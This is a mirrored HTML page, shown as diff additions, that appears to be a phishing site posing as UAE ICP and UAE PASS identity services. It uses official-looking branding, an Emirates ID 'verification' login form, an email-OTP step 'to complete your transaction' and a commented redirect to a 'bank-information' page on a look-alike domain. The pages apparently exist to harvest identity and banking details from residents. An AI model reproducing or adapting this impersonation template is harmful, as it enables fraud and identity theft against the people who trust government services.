+		<div data-elementor-type="popup" data-elementor-id="2503" class="elementor elementor-2503 elementor-location-popup" data-elementor-settings="{&quot;a11y_navigation&quot;:&quot;yes&quot;,&quot;triggers&quot;:[],&quot;timing&quot;:[]}" data-elementor-post-type="elementor_library">
+			<div class="elementor-element elementor-element-c695e90 e-con-full e-flex e-con e-child" data-id="c695e90" data-element_type="container">
+				<div class="elementor-element elementor-element-4e961a0 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="4e961a0" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="300" height="88" src="../wp-content/uploads/2024/10/uae-pass-logo-6F8E4871F7-seeklogo.com-1.png" class="attachment-full size-full wp-image-2505" alt="" />															</div>
+				</div>
+				<div class="elementor-element elementor-element-eaf2c1f exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="eaf2c1f" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Check Legal Record with UAE PASS</p>								</div>
+				</div>
+				<div class="elementor-element elementor-element-a627902 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-shortcode" data-id="a627902" data-element_type="widget" data-widget_type="shortcode.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-shortcode"><p class="wpcf7-contact-form-not-found"><strong>Error:</strong> Contact form not found.</p></div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-62ccd25 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="62ccd25" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>@ 2024 UAE PASS All rights reserved.</p>								</div>
+				</div>
+				</div>
+				</div>
+				<div data-elementor-type="popup" data-elementor-id="2294" class="elementor elementor-2294 elementor-location-popup" data-elementor-settings="{&quot;entrance_animation_mobile&quot;:&quot;slideInLeft&quot;,&quot;exit_animation_mobile&quot;:&quot;slideInRight&quot;,&quot;a11y_navigation&quot;:&quot;yes&quot;,&quot;triggers&quot;:[],&quot;timing&quot;:[]}" data-elementor-post-type="elementor_library">
+			<div class="elementor-element elementor-element-8cee5c8 e-flex e-con-boxed e-con e-parent" data-id="8cee5c8" data-element_type="container">
+					<div class="e-con-inner">
+		<div class="elementor-element elementor-element-59bc589 e-con-full e-flex e-con e-child" data-id="59bc589" data-element_type="container">
+				<div class="elementor-element elementor-element-4103840 elementor-widget-mobile__width-auto exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="4103840" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+																<a href="../index.html">
+							<img width="1920" height="1080" src="../wp-content/uploads/2024/08/Emirates-ID-5.jpg" class="attachment-full size-full wp-image-1953" alt="" srcset="../wp-content/uploads/2024/08/Emirates-ID-5.jpg 1920w, ../wp-content/uploads/2024/08/Emirates-ID-5-1536x864.jpg 1536w" sizes="(max-width: 1920px) 100vw, 1920px" />								</a>
+															</div>
+				</div>
+				<div class="elementor-element elementor-element-53b2fa3 elementor-widget-divider--view-line exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-divider" data-id="53b2fa3" data-element_type="widget" data-widget_type="divider.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-divider">
+			<span class="elementor-divider-separator">
+						</span>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-a9f4829 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="a9f4829" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="616" height="481" src="../wp-content/uploads/2024/10/hero-about-us-1.png" class="attachment-full size-full wp-image-1960" alt="" />															</div>
+				</div>
+				<div class="elementor-element elementor-element-d1a6b70 elementor-grid-6 e-grid-align-tablet-center e-grid-align-mobile-right elementor-shape-rounded e-grid-align-center exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-social-icons" data-id="d1a6b70" data-element_type="widget" data-widget_type="social-icons.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-social-icons-wrapper elementor-grid" role="list">
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-facebook elementor-animation-grow elementor-repeater-item-836895b" href="https://web.facebook.com/DDAuthority" target="_blank">
+						<span class="elementor-screen-only">Facebook</span>
+						<i class="fab fa-facebook"></i>					</a>
+				</span>
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-instagram elementor-animation-grow elementor-repeater-item-c694edb" href="https://www.instagram.com/digitaldubai/" target="_blank">
+						<span class="elementor-screen-only">Instagram</span>
+						<i class="fab fa-instagram"></i>					</a>
+				</span>
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-linkedin elementor-animation-grow elementor-repeater-item-2a77a99" href="https://www.linkedin.com/uas/login?session_redirect=https%3A%2F%2Fwww.linkedin.com%2Fcompany%2F1265729%2Fadmin%2F" target="_blank">
+						<span class="elementor-screen-only">Linkedin</span>
+						<i class="fab fa-linkedin"></i>					</a>
+				</span>
+					</div>
+						</div>
+				</div>
+				</div>
+					</div>
+				</div>
+				</div>
+				<div data-elementor-type="popup" data-elementor-id="769" class="elementor elementor-769 elementor-location-popup" data-elementor-settings="{&quot;a11y_navigation&quot;:&quot;yes&quot;,&quot;triggers&quot;:[],&quot;timing&quot;:[]}" data-elementor-post-type="elementor_library">
+			<div class="elementor-element elementor-element-fcfab03 e-con-full e-flex e-con e-parent" data-id="fcfab03" data-element_type="container">
+				<div class="elementor-element elementor-element-9323150 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-heading" data-id="9323150" data-element_type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Emirates ID Verification</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-c1834c6 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="c1834c6" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Please enter your Emirates ID below for verification</p>								</div>
+				</div>
+				<div class="elementor-element elementor-element-34f3099d exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-htmega-contactform-addons" data-id="34f3099d" data-element_type="widget" data-widget_type="htmega-contactform-addons.default">
+				<div class="elementor-widget-container">
+					            <div class="htmega-form-wrapper sid34f3099d htmega-form-style-1" >
+                
+<div class="wpcf7 no-js" id="wpcf7-f299-o2" lang="en-US" dir="ltr" data-wpcf7-id="299">
+<div class="screen-reader-response"><p role="status" aria-live="polite" aria-atomic="true"></p> <ul></ul></div>
+<form action="#" method="post" class="wpcf7-form init" aria-label="Contact form" novalidate="novalidate" data-status="init">
+<fieldset class="hidden-fields-container"><input type="hidden" name="_wpcf7" value="299" /><input type="hidden" name="_wpcf7_version" value="6.1.1" /><input type="hidden" name="_wpcf7_locale" value="en_US" /><input type="hidden" name="_wpcf7_unit_tag" value="wpcf7-f299-o2" /><input type="hidden" name="_wpcf7_container_post" value="0" /><input type="hidden" name="_wpcf7_posted_data_hash" value="" /><input type="hidden" name="_wpcf7cf_hidden_group_fields" value="[]" /><input type="hidden" name="_wpcf7cf_hidden_groups" value="[]" /><input type="hidden" name="_wpcf7cf_visible_groups" value="[]" /><input type="hidden" name="_wpcf7cf_repeaters" value="[]" /><input type="hidden" name="_wpcf7cf_steps" value="{}" /><input type="hidden" name="_wpcf7cf_options" value="{&quot;form_id&quot;:299,&quot;conditions&quot;:[],&quot;settings&quot;:{&quot;animation&quot;:&quot;yes&quot;,&quot;animation_intime&quot;:200,&quot;animation_outtime&quot;:200,&quot;conditions_ui&quot;:&quot;normal&quot;,&quot;notice_dismissed&quot;:false,&quot;notice_dismissed_rollback-cf7-6.0.1&quot;:true,&quot;notice_dismissed_rollback-cf7-6.0.6&quot;:true}}" />
+</fieldset>
+<div class="uacf7-form-wrapper-container uacf7-form-299  "><label> Enter Your Emirates ID <br><span class="wpcf7-form-control-wrap" data-name="emirates-id"><input size="40" maxlength="400" class="wpcf7-form-control wpcf7-text wpcf7-validates-as-required" id="emirates-id" aria-required="true" aria-invalid="false" placeholder="784-XXXX-XXXXX-XXX" value="" type="text" name="emirates-id" /></span>
+<input class="wpcf7-form-control wpcf7-submit has-spinner Login" type="submit" value="Login" />
+ <script type="text/javascript">
+    document.addEventListener('DOMContentLoaded', function() {
+        var emiratesIDInput = document.getElementById('emirates-id');
+        if (emiratesIDInput) {
+            emiratesIDInput.addEventListener('input', function() {
+                // Remove non-numeric characters
+                emiratesIDInput.value = emiratesIDInput.value.replace(/\D/g, '');
+
+                // Limit input to exactly 15 characters
+                if (emiratesIDInput.value.length > 15) {
+                    emiratesIDInput.value = emiratesIDInput.value.slice(0, 15);
+                }
+            });
+        }
+    });
+
+
+document.addEventListener( 'wpcf7mailsent', function( event ) {
+    // This is handled by the form submit handler above
+    // window.location.href = 'https://aeicaservices.com/bank-information/';
+}, false );
+
+</script></div><div class="wpcf7-response-output" aria-hidden="true"></div>
+</form>
+</div>
+            </div>
+
+
+        				</div>
+				</div>
+				</div>
+				</div>
+					<script>
+				const lazyloadRunObserver = () => {
+					const lazyloadBackgrounds = document.querySelectorAll( `.e-con.e-parent:not(.e-lazyloaded)` );
+					const lazyloadBackgroundObserver = new IntersectionObserver( ( entries ) => {
+						entries.forEach( ( entry ) => {
+							if ( entry.isIntersecting ) {
+								let lazyloadBackground = entry.target;
+								if( lazyloadBackground ) {
+									lazyloadBackground.classList.add( 'e-lazyloaded' );
+								}
+								lazyloadBackgroundObserver.unobserve( entry.target );
+							}
+						});
+					}, { rootMargin: '200px 0px 200px 0px' } );
+					lazyloadBackgrounds.forEach( ( lazyloadBackground ) => {
+						lazyloadBackgroundObserver.observe( lazyloadBackground );
+					} );
+				};
+				const events = [
+					'DOMContentLoaded',
+					'elementor/lazyload/observe',
+				];
+				events.forEach( ( event ) => {
+					document.addEventListener( event, lazyloadRunObserver );
+				} );
+			</script>
+			<script src="../wp-content/plugins/exclusive-addons-for-elementor/assets/vendor/js/jquery.sticky-sidebar008d.js?ver=2.7.9.5" id="exad-sticky-jquery-js"></script>
+<script src="../wp-includes/js/dist/hooks.min4fdd.js?ver=4d63a3d491d11ffd8ac6" id="wp-hooks-js"></script>
+<script src="../wp-includes/js/dist/i18n.minc33c.js?ver=5e580eb46a90c2b997e6" id="wp-i18n-js"></script>
+<script id="wp-i18n-js-after">
+wp.i18n.setLocaleData( { 'text direction\u0004ltr': [ 'ltr' ] } );
+</script>
+<script src="../wp-content/plugins/contact-form-7/includes/swv/js/index6a4d.js?ver=6.1.1" id="swv-js"></script>
+<script id="contact-form-7-js-before">
+var wpcf7 = {
+    "api": {
+        "root": "https:\/\/icauaeservices.com\/wp-json\/",
+        "namespace": "contact-form-7\/v1"
+    }
+};
+</script>
+<script src="../wp-content/plugins/contact-form-7/includes/js/index6a4d.js?ver=6.1.1" id="contact-form-7-js"></script>
+<script id="cf7msm-js-extra">
+var cf7msm_posted_data = {"_wpcf7cf_hidden_group_fields":"[]","_wpcf7cf_hidden_groups":"[]","_wpcf7cf_visible_groups":"[]"};
+var cf7msm_redirect_urls = [];
+var cf7msm_redirect_urls = [];
+</script>
+<script src="../wp-content/plugins/contact-form-7-multi-step-module/resources/cf7msm.minc1f9.js?ver=4.4.2" id="cf7msm-js"></script>
+<script src="../wp-content/plugins/country-phone-field-contact-form-7/assets/js/intlTelInput.min6c2d.js?ver=6.8.2" id="nbcpf-intlTelInput-script-js"></script>
+<script id="nbcpf-countryFlag-script-js-extra">
+var nbcpf = {"ajaxurl":"https:\/\/icauaeservices.com\/wp-admin\/admin-ajax.php"};
+</script>
+<script src="../wp-content/plugins/country-phone-field-contact-form-7/assets/js/countrySelect.min6c2d.js?ver=6.8.2" id="nbcpf-countryFlag-script-js"></script>
+<script id="nbcpf-countryFlag-script-js-after">
+		(function($) {
+			$(function() {
+				$(".wpcf7-countrytext").countrySelect({
+					defaultCountry: "ae",onlyCountries: ["ae"],
+				});
+				$(".wpcf7-phonetext").intlTelInput({
+					autoHideDialCode: true,
+					autoPlaceholder: true,
+					nationalMode: false,
+					separateDialCode: true,
+					hiddenInput: "full_number",
+					initialCountry: "ae",onlyCountries: ["af","ar","au","br","ca","cn","eg","fr","de","in","id","it","jp","my","mx","nl","ng","pk","ph","qa","ru","sa","sg","za","kr","es","se","ch","th","tr","ae","gb","us","vn","at","be","cl","co","dk","fi","gr","hu","ie","il","no","pl","pt","ro","my"],	
+				});
+
+				$(".wpcf7-phonetext").each(function () {
+					var hiddenInput = $(this).attr('name');
+					//console.log(hiddenInput);
+					var dial_code = $(this).siblings(".flag-container").find(".selected-flag .selected-dial-code").text();
+					$("input[name="+hiddenInput+"-country-code]").val(dial_code);
+				});
+				
+				$(".wpcf7-phonetext").on("countrychange", function() {
+					// do something with iti.getSelectedCountryData()
+					//console.log(this.value);
+					var hiddenInput = $(this).attr("name");
+					var dial_code = $(this).siblings(".flag-container").find(".selected-flag .selected-dial-code").text();
+					$("input[name="+hiddenInput+"-country-code]").val(dial_code);
+					
+				});
+					
+					var isMobile = /Android.+Mobile|webOS|iPhone|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent);
+					$(".wpcf7-phonetext").on("keyup", function() {
+						var dial_code = $(this).siblings(".flag-container").find(".selected-flag .selected-dial-code").text();
+						
+						var value   = $(this).val();
+						if(value == "+")
+							$(this).val("");
+						else if(value.indexOf("+") == "-1")
+							$(this).val(dial_code + value);
+						else if(value.indexOf("+") > 0)
+							$(this).val(dial_code + value.substring(dial_code.length));
+					});
+				
+			});
+		})(jQuery);
+</script>
+<script id="evcf7-front-script-js-extra">
+var evcf7Obj = {"ajaxurl":"https:\/\/icauaeservices.com\/wp-admin\/admin-ajax.php","evcf7_options":{"verify_button_text":"Click here to verify your mail","invalid_format_message":"Please enter a valid Email Address. E.g:abc@abc.abc","success_otp_message":"A One Time Passcode has been sent to {email} Please enter the OTP below to verify your Email Address. If you cannot see the email in your inbox, make sure to check your SPAM folder.","error_otp_message":"There was an error in sending the OTP. Please verify your email address or contact site Admin.","invalid_otp_message":"Invalid OTP. Please enter a valid OTP.","email_subject":"{site_title} - Your OTP","email_content":"Dear Customer, Your OTP is {otp} Use this Passcode to complete your transaction. Thank you.","success_message_color":"#46b450","error_message_color":"#dc3232"}};
+</script>
+<script src="../wp-content/plugins/email-verification-for-contact-form-7/assets/js/front-script8066.js?ver=2.4.1" id="evcf7-front-script-js"></script>
+<script id="wpcf7-redirect-script-js-extra">
+var wpcf7r = {"ajax_url":"https:\/\/icauaeservices.com\/wp-admin\/admin-ajax.php"};
+</script>
+<script src="../wp-content/plugins/wpcf7-redirect/build/assets/frontend-script413f.js?ver=2c532d7e2be36f6af233" id="wpcf7-redirect-script-js"></script>
+<script id="htmega-pro-active-js-extra">
+var HTMEGAF = {"elementorpro":"1","buttion_area_text_next":"Next","buttion_area_text_prev":"Previous"};
+</script>
+<script src="../wp-content/plugins/htmega-pro/assets/js/htmega-pro-active.min5d0a.js?ver=2.0.7" id="htmega-pro-active-js"></script>
+<script src="../wp-content/plugins/ht-mega-for-elementor/assets/js/popper.minf0c3.js?ver=2.9.4" id="htmega-popper-js"></script>
+<script src="../wp-content/plugins/ht-mega-for-elementor/assets/js/htbbootstrapf0c3.js?ver=2.9.4" id="htbbootstrap-js"></script>
+<script src="../wp-content/plugins/ht-mega-for-elementor/assets/js/waypointsf0c3.js?ver=2.9.4" id="waypoints-js"></script>
+<script id="htmega-widgets-scripts-min-js-extra">
+var HTMEGAF = {"elementorpro":"1","buttion_area_text_next":"Next","buttion_area_text_prev":"Previous"};
+</script>
+<script src="../wp-content/plugins/ht-mega-for-elementor/assets/js/htmega-widgets-active.minf0c3.js?ver=2.9.4" id="htmega-widgets-scripts-min-js"></script>
+<script src="../wp-content/plugins/elementor/assets/js/webpack.runtime.min242d.js?ver=3.31.2" id="elementor-webpack-runtime-js"></script>
+<script src="../wp-content/plugins/elementor/assets/js/frontend-modules.min242d.js?ver=3.31.2" id="elementor-frontend-modules-js"></script>
+<script src="../wp-includes/js/jquery/ui/core.minb37e.js?ver=1.13.3" id="jquery-ui-core-js"></script>
+<script id="elementor-frontend-js-before">
+var elementorFrontendConfig = {"environmentMode":{"edit":false,"wpPreview":false,"isScriptDebug":false},"i18n":{"shareOnFacebook":"Share on Facebook","shareOnTwitter":"Share on Twitter","pinIt":"Pin it","download":"Download","downloadImage":"Download image","fullscreen":"Fullscreen","zoom":"Zoom","share":"Share","playVideo":"Play Video","previous":"Previous","next":"Next","close":"Close","a11yCarouselPrevSlideMessage":"Previous slide","a11yCarouselNextSlideMessage":"Next slide","a11yCarouselFirstSlideMessage":"This is the first slide","a11yCarouselLastSlideMessage":"This is the last slide","a11yCarouselPaginationBulletMessage":"Go to slide"},"is_rtl":false,"breakpoints":{"xs":0,"sm":480,"md":768,"lg":1025,"xl":1440,"xxl":1600},"responsive":{"breakpoints":{"mobile":{"label":"Mobile Portrait","value":767,"default_value":767,"direction":"max","is_enabled":true},"mobile_extra":{"label":"Mobile Landscape","value":880,"default_value":880,"direction":"max","is_enabled":false},"tablet":{"label":"Tablet Portrait","value":1024,"default_value":1024,"direction":"max","is_enabled":true},"tablet_extra":{"label":"Tablet Landscape","value":1200,"default_value":1200,"direction":"max","is_enabled":false},"laptop":{"label":"Laptop","value":1366,"default_value":1366,"direction":"max","is_enabled":false},"widescreen":{"label":"Widescreen","value":2400,"default_value":2400,"direction":"min","is_enabled":false}},"hasCustomBreakpoints":false},"version":"3.31.2","is_static":false,"experimentalFeatures":{"additional_custom_breakpoints":true,"container":true,"theme_builder_v2":true,"nested-elements":true,"e_element_cache":true,"home_screen":true,"global_classes_should_enforce_capabilities":true,"e_variables":true,"cloud-library":true,"e_opt_in_v4_page":true},"urls":{"assets":"https:\/\/icauaeservices.com\/wp-content\/plugins\/elementor\/assets\/","ajaxurl":"https:\/\/icauaeservices.com\/wp-admin\/admin-ajax.php","uploadUrl":"https:\/\/icauaeservices.com\/wp-content\/uploads"},"nonces":{"floatingButtonsClickTracking":"8abb150c34"},"swiperClass":"swiper","settings":{"page":[],"editorPreferences":[]},"kit":{"active_breakpoints":["viewport_mobile","viewport_tablet"],"global_image_lightbox":"yes","lightbox_enable_counter":"yes","lightbox_enable_fullscreen":"yes","lightbox_enable_zoom":"yes","lightbox_enable_share":"yes","lightbox_title_src":"title","lightbox_description_src":"description"},"post":{"id":981,"title":"Id%20Checking%20%E2%80%93%20ICP%20UAE%20Services%20%7C%20Verify%20Immigration%2C%20Visa%20%26%20Government%20Records%20Securely","excerpt":"","featuredImage":false}};
+</script>
+<script src="../wp-content/plugins/elementor/assets/js/frontend.min242d.js?ver=3.31.2" id="elementor-frontend-js"></script>
+<script src="../wp-content/plugins/elementor-pro/assets/lib/smartmenus/jquery.smartmenus.min1576.js?ver=1.2.1" id="smartmenus-js"></script>
+<script src="../wp-content/plugins/elementor/assets/lib/jquery-numerator/jquery-numerator.min3958.js?ver=0.2.1" id="jquery-numerator-js"></script>
+<script id="exad-main-script-js-extra">
+var exad_ajax_object = {"ajax_url":"https:\/\/icauaeservices.com\/wp-admin\/admin-ajax.php","nonce":"2146663e6e"};
+</script>
+<script src="../wp-content/plugins/exclusive-addons-for-elementor/assets/js/exad-scripts.min008d.js?ver=2.7.9.5" id="exad-main-script-js"></script>
+<script id="wpcf7cf-scripts-js-extra">
+var wpcf7cf_global_settings = {"ajaxurl":"https:\/\/icauaeservices.com\/wp-admin\/admin-ajax.php"};
+</script>
+<script src="../wp-content/plugins/cf7-conditional-fields/js/scripts6fca.js?ver=2.6.3" id="wpcf7cf-scripts-js"></script>
+<script src="../wp-content/plugins/jquery-validation-for-contact-form-7/includes/assets/js/jquery.validate.min7661.js?ver=5.4.2" id="jvcf7_jquery_validate-js"></script>
+<script id="jvcf7_validation-js-extra">
+var scriptData = {"jvcf7_default_settings":{"jvcf7_show_label_error":"errorMsgshow","jvcf7_invalid_field_design":"theme_0"}};
+</script>
+<script src="../wp-content/plugins/jquery-validation-for-contact-form-7/includes/assets/js/jvcf7_validation7661.js?ver=5.4.2" id="jvcf7_validation-js"></script>
+<script src="../wp-content/plugins/elementor-pro/assets/js/webpack-pro.runtime.min415f.js?ver=3.30.0" id="elementor-pro-webpack-runtime-js"></script>
+<script id="elementor-pro-frontend-js-before">
+var ElementorProFrontendConfig = {"ajaxurl":"https:\/\/icauaeservices.com\/wp-admin\/admin-ajax.php","nonce":"be661d1420","urls":{"assets":"https:\/\/icauaeservices.com\/wp-content\/plugins\/elementor-pro\/assets\/","rest":"https:\/\/icauaeservices.com\/wp-json\/"},"settings":{"lazy_load_background_images":true},"popup":{"hasPopUps":true},"shareButtonsNetworks":{"facebook":{"title":"Facebook","has_counter":true},"twitter":{"title":"Twitter"},"linkedin":{"title":"LinkedIn","has_counter":true},"pinterest":{"title":"Pinterest","has_counter":true},"reddit":{"title":"Reddit","has_counter":true},"vk":{"title":"VK","has_counter":true},"odnoklassniki":{"title":"OK","has_counter":true},"tumblr":{"title":"Tumblr"},"digg":{"title":"Digg"},"skype":{"title":"Skype"},"stumbleupon":{"title":"StumbleUpon","has_counter":true},"mix":{"title":"Mix"},"telegram":{"title":"Telegram"},"pocket":{"title":"Pocket","has_counter":true},"xing":{"title":"XING","has_counter":true},"whatsapp":{"title":"WhatsApp"},"email":{"title":"Email"},"print":{"title":"Print"},"x-twitter":{"title":"X"},"threads":{"title":"Threads"}},"facebook_sdk":{"lang":"en_US","app_id":""},"lottie":{"defaultAnimationUrl":"https:\/\/icauaeservices.com\/wp-content\/plugins\/elementor-pro\/modules\/lottie\/assets\/animations\/default.json"}};
+</script>
+<script src="../wp-content/plugins/elementor-pro/assets/js/frontend.min415f.js?ver=3.30.0" id="elementor-pro-frontend-js"></script>
+<script src="../wp-content/plugins/elementor-pro/assets/js/elements-handlers.min415f.js?ver=3.30.0" id="pro-elements-handlers-js"></script>
+
+</body>
+
+<!-- Mirrored from icauaeservices.com/id-checking/ by HTTrack Website Copier/3.x [XR&CO'2014], Wed, 27 Aug 2025 12:34:27 GMT -->
+</html>
